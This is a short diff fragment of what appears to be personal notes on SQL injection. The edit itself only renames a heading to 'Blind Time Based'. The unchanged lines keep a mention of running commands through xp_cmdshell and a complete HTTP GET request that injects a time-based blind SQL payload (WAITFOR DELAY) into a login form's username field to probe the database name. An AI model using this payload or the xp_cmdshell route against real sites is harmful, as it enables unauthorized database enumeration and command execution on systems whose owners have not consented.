@@ -5,7 +5,7 @@ before Learn Also you can pass any cmd to xp_cmd when is Enable but with Permeat
 
 
 
-## i Have Website Exploit with Sql linjection Time Based
+## i Have Website Exploit with Sql linjection Blind Time Based
 
 <code>GET /loginform.asp?uname='+IF+LEN(DB_NAME())=5+waitfor+delay+'0:0:10'--+-&psw=sks HTTP/1.1</code>
 
